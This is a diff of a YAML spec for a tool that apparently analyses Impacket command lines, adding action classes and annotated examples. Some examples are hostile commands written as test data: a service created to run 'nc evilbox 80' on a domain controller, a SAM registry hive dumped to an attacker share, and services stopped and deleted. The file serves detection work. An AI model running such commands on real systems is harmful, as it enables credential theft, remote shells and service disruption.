@@ -33,21 +33,32 @@ operands:
   - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
   - {kind: host, forms: [unc], repeat: true}
 stdin: sent
+classes:
+  - {class: stopper, when: {valued: {"": {re: "shutdown|stop|taskkill"}}}}
+  - {class: deleter, when: {valued: {"": {re: "delete|remove"}}}}
+  - {class: changer, when: {valued: {"": {re: "add|change|create|install|start"}}}}
+  - {class: changer, when: {given: ["-newhashes", "-newpass"]}}
 examples:
   - line: "changepasswd.py -p ldap -timeout 5 -altuser evil.io -altpass evil.io -althash evil.io -althashes evil.io -newpass evil.io -newhashes evil.io -hashes evil.io -aesKey evil.io acme/u:p@dbhost"
     contacts: [dbhost]
     mentions: [evil.io]
+    acts: {changer: [target]}
   - line: "rpcdump.py dc01 -target-ip dc02"
     contacts: [dc01, dc02]
   - line: "DumpNTLMInfo.py -port 445 dc01"
     contacts: [dc01]
   - line: "lookupsid.py -lookup-domain CORP -lookup-name x acme/u:p@dc01 5000"
     contacts: [dc01]
+    acts: {}
   - line: "mqtt_check.py -client-id x -port 1883 u:p@mq01"
     contacts: [mq01]
   - line: "services.py acme/u:p@dc01 create -name x -display x -path 'nc evilbox 80'"
     contacts: [dc01, evilbox]
     runs: [services.py]
+    acts: {changer: [target]}
+  - line: "services.py acme/u:p@dc01 stop -name spooler; services.py acme/u:p@dc01 delete -name svc"
+    contacts: [dc01]
+    acts: {stopper: [target], deleter: [target]}
   - line: "reg.py acme/u:p@dc01 save -keyName 'HKLM\\SAM' -o '\\\\atk01\\share'"
     contacts: [dc01, atk01]
   - line: "Get-GPPPassword.py -xmlfile policy.xml LOCAL"
